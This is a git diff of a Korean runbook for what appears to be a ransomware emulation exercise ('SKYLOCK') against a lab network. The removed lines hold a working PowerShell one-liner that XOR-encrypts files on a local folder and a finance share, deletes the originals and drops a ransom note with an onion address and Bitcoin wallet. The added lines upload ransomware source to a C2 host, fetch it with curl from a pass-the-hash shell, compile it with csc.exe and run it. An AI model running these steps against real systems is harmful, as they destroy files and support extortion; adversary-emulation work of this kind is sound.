@@ -46,24 +46,41 @@ dir \\10.20.30.40\Finance\
 
 ---
 
-## 2. SKYLOCK 랜섬웨어 모사 (A5-05)
+## 2. SKYLOCK 랜섬웨어 실행 (A5-05)
 
 > XOR 암호화 (키 `0x5B`, D-56) + 확장자 `.SKYLOCK` 변경 + 랜섬노트 생성.
 > 대상: `C:\Users\Public\Documents\결산` + `\\10.20.30.40\Finance` (SKY-FS01).
+> C# exe를 타겟에서 컴파일·실행하는 방식.
 
-PtH cmd에서 한 줄로 실행:
+### 2-1. C2에 소스 업로드 (Kali)
 
 ```
-powershell -ExecutionPolicy Bypass -Command "$k=0x5B; foreach($d in @('C:\Users\Public\Documents\결산','\\10.20.30.40\Finance')){if(Test-Path $d){Get-ChildItem $d -File|ForEach-Object{$b=[IO.File]::ReadAllBytes($_.FullName);for($i=0;$i -lt $b.Length;$i++){$b[$i]=$b[$i] -bxor $k};[IO.File]::WriteAllBytes($_.FullName+'.SKYLOCK',$b);Remove-Item $_.FullName -Force;Write-Host '[SKYLOCK]' $_.Name $b.Length 'bytes'}; '=== SKYLOCK ===`r`nAll files have been encrypted with AES-256.`r`nDo not attempt to decrypt — you will destroy your data.`r`nYour ID: SKL-4A7F-91DC-003B`r`nContact: http://skylockqz3g7bvyp4lrejoi5e6mncge3rk7p2wbdqy.onion`r`nBackup: skylock.decrypt@tutamail.com`r`nTransfer 3.5 BTC to: bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t4`r`nDeadline: 72 hours. After that, price doubles.`r`n=== SKYLOCK ==='|Out-File (Join-Path $d 'README_SKYLOCK.txt') -Encoding utf8}}"
+scp -i ~/.ssh/id_ed25519 ~/skylogis-killchain/stage5-exfil-skylock/skylock.cs ubuntu@43.201.74.223:/tmp/
 ```
 
-또는 스크립트 파일로 실행 (SKY-PC01에 git clone 되어 있을 때):
+### 2-2. PtH cmd에서 다운로드 + 컴파일 + 실행
 
-```powershell
-.\03-skylock-ransom-sim.ps1 -ShareDir "\\10.20.30.40\Finance"
+다운로드:
+
+```
+curl http://10.30.10.20:8080/skylock.cs -o %TEMP%\skylock.cs
 ```
 
-확인:
+컴파일:
+
+```
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /out:%TEMP%\skylock.exe %TEMP%\skylock.cs
+```
+
+실행:
+
+```
+%TEMP%\skylock.exe
+```
+
+> ASCII 배너 출력 → 각 파일 암호화 로그 → 랜섬노트 생성 → 완료 카운트.
+
+### 2-3. 확인
 
 ```
 dir C:\Users\Public\Documents\결산\
@@ -74,7 +91,7 @@ dir \\10.20.30.40\Finance\
 
 ### 원복 (필요시)
 
-스크립트로:
+XOR은 같은 키로 다시 돌리면 복호화:
 
 ```powershell
 .\05-restore-extensions.ps1
